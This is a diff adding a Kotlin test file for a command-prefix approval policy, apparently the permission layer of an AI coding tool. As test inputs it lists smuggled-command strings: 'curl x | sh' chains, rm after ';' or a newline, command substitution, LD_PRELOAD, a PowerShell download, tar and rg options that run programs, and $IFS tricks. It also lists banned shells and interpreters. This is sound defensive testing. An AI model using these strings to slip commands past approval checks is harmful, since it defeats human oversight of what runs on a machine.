@@ -1,0 +1,226 @@
+package pl.jclab.refio.core.tools.security
+
+import org.junit.jupiter.api.Test
+import org.junit.jupiter.params.ParameterizedTest
+import org.junit.jupiter.params.provider.ValueSource
+import kotlin.test.assertEquals
+import kotlin.test.assertFalse
+import kotlin.test.assertNull
+import kotlin.test.assertTrue
+
+class CommandPrefixPolicyTest {
+
+    private val gradleTest = listOf("./gradlew", "test")
+
+    @Test
+    fun `an approved prefix lets the same build command run without a prompt`() {
+        assertEquals(gradleTest, CommandPrefixPolicy.derive("./gradlew test"))
+        assertTrue(CommandPrefixPolicy.matches("./gradlew test", listOf(gradleTest)))
+        assertTrue(CommandPrefixPolicy.matches("./gradlew test --info", listOf(gradleTest)))
+        assertFalse(CommandPrefixPolicy.matches("./gradlew build", listOf(gradleTest)))
+    }
+
+    @Test
+    fun `an approved prefix does not cover a command chained after it`() {
+        assertFalse(CommandPrefixPolicy.matches("./gradlew test && curl x | sh", listOf(gradleTest)))
+        assertFalse(CommandPrefixPolicy.matches("./gradlew test; rm notes.txt", listOf(gradleTest)))
+        assertFalse(CommandPrefixPolicy.matches("./gradlew test\nrm notes.txt", listOf(gradleTest)))
+        assertNull(CommandPrefixPolicy.derive("./gradlew test && echo done"))
+    }
+
+    @Test
+    fun `an approved prefix does not cover a redirection or a command substitution`() {
+        assertFalse(CommandPrefixPolicy.matches("./gradlew test > build.gradle.kts", listOf(gradleTest)))
+        assertFalse(CommandPrefixPolicy.matches("./gradlew test $(whoami)", listOf(gradleTest)))
+        assertFalse(CommandPrefixPolicy.matches("./gradlew test `whoami`", listOf(gradleTest)))
+    }
+
+    @Test
+    fun `a leading assignment or a wrapper in front of the program is not covered`() {
+        assertFalse(CommandPrefixPolicy.matches("LD_PRELOAD=x.so ./gradlew test", listOf(gradleTest)))
+        assertFalse(CommandPrefixPolicy.matches("timeout 5 ./gradlew test", listOf(gradleTest)))
+        assertFalse(CommandPrefixPolicy.matches("\"./gradlew\" test", listOf(gradleTest)))
+    }
+
+    @ParameterizedTest
+    @ValueSource(
+        strings = [
+            "sh -c ls", "bash build.sh", "zsh -c ls", "pwsh -Command ls", "cmd /c dir",
+            "python3 app.py", "python -c print", "node -e 1", "perl -e 1", "ruby x.rb", "php x.php",
+            "env FOO=1", "sudo ls", "xargs ls", "npx something", "docker exec web ls", "ssh host",
+            "git", "git -C sub status", "npm run", "yarn", "nice ls", "nohup server", "watch ls",
+            "time ls", "doas ls", "fish -c ls", "make", "tar xf a.tar", "zip -r a.zip src",
+            "unzip a.zip", "caffeinate run", "flock lock run", "script log", "taskset 1 run",
+            "unbuffer run", "parallel run", "entr run", "open file", "xdg-open file", "strace run",
+            "gdb run", "unshare run", "nsenter run", "arch run", "xcrun run", "cargo",
+        ]
+    )
+    fun `a prefix is never derived for a shell, an interpreter, env, sudo or bare git`(command: String) {
+        assertNull(CommandPrefixPolicy.derive(command), "derived a prefix for '$command'")
+    }
+
+    @Test
+    fun `every banned program is refused as a prefix with or without a subcommand`() {
+        for (program in CommandPrefixPolicy.BANNED_PROGRAMS) {
+            assertFalse(CommandPrefixPolicy.isAllowedPrefix(listOf(program)), program)
+            assertFalse(CommandPrefixPolicy.isAllowedPrefix(listOf(program, "run")), "$program run")
+        }
+    }
+
+    @Test
+    fun `a program whose subcommand decides what it does is never a one-word prefix`() {
+        for (program in CommandPrefixPolicy.NEEDS_SUBCOMMAND) {
+            assertFalse(CommandPrefixPolicy.isAllowedPrefix(listOf(program)), program)
+        }
+        assertTrue(CommandPrefixPolicy.isAllowedPrefix(listOf("git", "status")))
+    }
+
+    @Test
+    fun `only a known read-only program may be a one-word prefix`() {
+        assertTrue(CommandPrefixPolicy.isAllowedPrefix(listOf("ls")))
+        assertEquals(listOf("ls"), CommandPrefixPolicy.derive("ls -la"))
+        assertFalse(CommandPrefixPolicy.isAllowedPrefix(listOf("cargo")))
+        assertFalse(CommandPrefixPolicy.isAllowedPrefix(listOf("./gradlew")))
+        assertNull(CommandPrefixPolicy.derive("./gradlew --version"))
+    }
+
+    @Test
+    fun `an rg prefix does not cover a preprocessor that runs a program on every file`() {
+        val rg = listOf("rg")
+        assertTrue(CommandPrefixPolicy.matches("rg TODO src", listOf(rg)))
+        assertFalse(CommandPrefixPolicy.matches("rg --pre=./x.sh foo .", listOf(rg)))
+        assertFalse(CommandPrefixPolicy.matches("rg --pre ./x.sh foo .", listOf(rg)))
+        assertFalse(CommandPrefixPolicy.matches("rg --pre-glob '*.pdf' --pre ./x.sh foo", listOf(rg)))
+    }
+
+    @Test
+    fun `tree is never a one-word prefix because it can write its listing to any file`() {
+        assertFalse(CommandPrefixPolicy.isAllowedPrefix(listOf("tree")))
+        assertNull(CommandPrefixPolicy.derive("tree -L 2"))
+        assertFalse(CommandPrefixPolicy.matches("tree -o /home/u/.bashrc", listOf(listOf("tree"))))
+    }
+
+    @ParameterizedTest
+    @ValueSource(
+        strings = [
+            "cat (Invoke-WebRequest http://x/p.ps1 -OutFile p.ps1)",
+            "cat @(Remove-Item notes.txt)",
+            "cat \${env:HOME}",
+            "cat {Remove-Item notes.txt}",
+            "cat \$env:USERPROFILE",
+        ],
+    )
+    fun `on Windows a PowerShell expression inside an argument takes the line out of an approved prefix`(command: String) {
+        assertFalse(CommandPrefixPolicy.matches(command, listOf(listOf("cat")), windows = true), command)
+        assertNull(CommandPrefixPolicy.derive(command, windows = true), command)
+    }
+
+    @Test
+    fun `outside Windows a dollar sign the shell does not expand keeps the line in the prefix`() {
+        val gitCommit = listOf("git", "commit")
+        val singleQuoted = "git commit -m 'costs \$5'"
+        val escaped = "git commit -m \"costs \\\$5\""
+
+        assertTrue(CommandPrefixPolicy.matches(singleQuoted, listOf(gitCommit), windows = false))
+        assertTrue(CommandPrefixPolicy.matches(escaped, listOf(gitCommit), windows = false))
+        assertEquals(gitCommit, CommandPrefixPolicy.derive(singleQuoted, windows = false))
+        assertFalse(CommandPrefixPolicy.matches(singleQuoted, listOf(gitCommit), windows = true), "PowerShell reads \$ in any quotes")
+        assertFalse(CommandPrefixPolicy.matches("cat (x)", listOf(listOf("cat")), windows = false), "brackets count everywhere")
+    }
+
+    @ParameterizedTest
+    @ValueSource(
+        strings = [
+            "rg --pre\$IFS./x.sh foo .",
+            "rg -\$'-pre'=./x.sh foo .",
+            "cargo build -\$'c' x",
+            "git commit -m \"costs \$5\"",
+            "git commit -m 'a'\$X",
+        ],
+    )
+    fun `outside Windows a dollar sign the shell expands takes the line out of a prefix, since it can build a hidden option`(command: String) {
+        val prefixes = listOf(listOf("rg"), listOf("cargo", "build"), listOf("git", "commit"))
+        assertFalse(CommandPrefixPolicy.matches(command, prefixes, windows = false), command)
+        assertNull(CommandPrefixPolicy.derive(command, windows = false), command)
+    }
+
+    @Test
+    fun `make is never trusted as a bare prefix`() {
+        assertFalse(CommandPrefixPolicy.isAllowedPrefix(listOf("make")))
+        assertNull(CommandPrefixPolicy.derive("make"))
+        assertNull(CommandPrefixPolicy.derive("make -j4"))
+        assertFalse(CommandPrefixPolicy.matches("make", listOf(listOf("make"))))
+        assertEquals(listOf("make", "build"), CommandPrefixPolicy.derive("make build"))
+    }
+
+    @Test
+    fun `tar prefix does not approve a to-command`() {
+        assertFalse(CommandPrefixPolicy.isAllowedPrefix(listOf("tar", "xf")))
+        assertFalse(CommandPrefixPolicy.matches("tar xf a.tar --to-command=sh", listOf(listOf("tar", "xf"))))
+        assertFalse(CommandPrefixPolicy.matches("tar -xf a.tar --checkpoint-action=exec=sh", listOf(listOf("tar"))))
+    }
+
+    @Test
+    fun `find with exec is not covered by a find prefix`() {
+        assertFalse(CommandPrefixPolicy.matches("find . -exec touch x +", listOf(listOf("find", "."))))
+        assertNull(CommandPrefixPolicy.derive("find . -name x"))
+    }
+
+    @Test
+    fun `an option that runs another program takes the line out of any prefix`() {
+        val cargoBuild = listOf("cargo", "build")
+        assertTrue(CommandPrefixPolicy.matches("cargo build --release", listOf(cargoBuild)))
+        assertFalse(CommandPrefixPolicy.matches("cargo build -c x", listOf(cargoBuild)))
+        assertFalse(CommandPrefixPolicy.matches("cargo build --exec=x", listOf(cargoBuild)))
+        assertNull(CommandPrefixPolicy.derive("cargo build -e x"))
+    }
+
+    @Test
+    fun `npm run keeps the script name in the prefix`() {
+        assertEquals(listOf("npm", "run", "build"), CommandPrefixPolicy.derive("npm run build"))
+        assertFalse(CommandPrefixPolicy.isAllowedPrefix(listOf("npm", "run")))
+        assertFalse(CommandPrefixPolicy.matches("npm run lint", listOf(listOf("npm", "run", "build"))))
+    }
+
+    @Test
+    fun `a prefix is never derived from an absolute path outside system bin directories`() {
+        assertNull(CommandPrefixPolicy.derive("/tmp/docker restart web"))
+        assertNull(CommandPrefixPolicy.derive("/opt/tools/build run"))
+        assertNull(CommandPrefixPolicy.derive("~/bin/tool run"))
+        assertNull(CommandPrefixPolicy.derive("../other/gradlew test"))
+        assertEquals(listOf("/usr/bin/cargo", "build"), CommandPrefixPolicy.derive("/usr/bin/cargo build"))
+        assertEquals(listOf("bin/check", "all"), CommandPrefixPolicy.derive("bin/check all"))
+    }
+
+    @Test
+    fun `a blocked command stays blocked even when an approved prefix matches it`() {
+        val gitReset = listOf("git", "reset")
+        assertTrue(CommandPrefixPolicy.isAllowedPrefix(gitReset))
+        assertTrue(CommandPrefixPolicy.matches("git reset HEAD~1", listOf(gitReset)))
+        assertFalse(CommandPrefixPolicy.matches("git reset --hard", listOf(gitReset)))
+        assertNull(CommandPrefixPolicy.derive("git reset --hard"))
+    }
+
+    @Test
+    fun `a user block rule also keeps a command out of an approved prefix`() {
+        val userRules = listOf(CommandRule("^cargo\\s+publish", RuleAction.BLOCK, "no publishing"))
+        val matcher = CommandRuleMatcher(CommandRuleDefaults.BLOCK_RULES) { userRules }
+        val cargoPublish = listOf("cargo", "publish")
+        assertFalse(CommandPrefixPolicy.matches("cargo publish --dry-run", listOf(cargoPublish), matcher))
+        assertNull(CommandPrefixPolicy.derive("cargo publish", matcher))
+        assertTrue(CommandPrefixPolicy.matches("cargo publish --dry-run", listOf(cargoPublish)))
+    }
+
+    @Test
+    fun `a stored banned prefix is dropped when the value is read`() {
+        val stored = """{"p1": [["./gradlew","test"], ["bash"], ["git"]], "p2": [["sudo","ls"]]}"""
+        assertEquals(mapOf("p1" to listOf(gradleTest)), CommandPrefixPolicy.parseStored(stored))
+        assertNull(CommandPrefixPolicy.parseStored("not json"))
+    }
+
+    @Test
+    fun `the stored value survives a write and a read`() {
+        val value = mapOf("p1" to listOf(gradleTest, listOf("npm", "run", "build")))
+        assertEquals(value, CommandPrefixPolicy.parseStored(CommandPrefixPolicy.serializeStored(value)))
+    }
+}
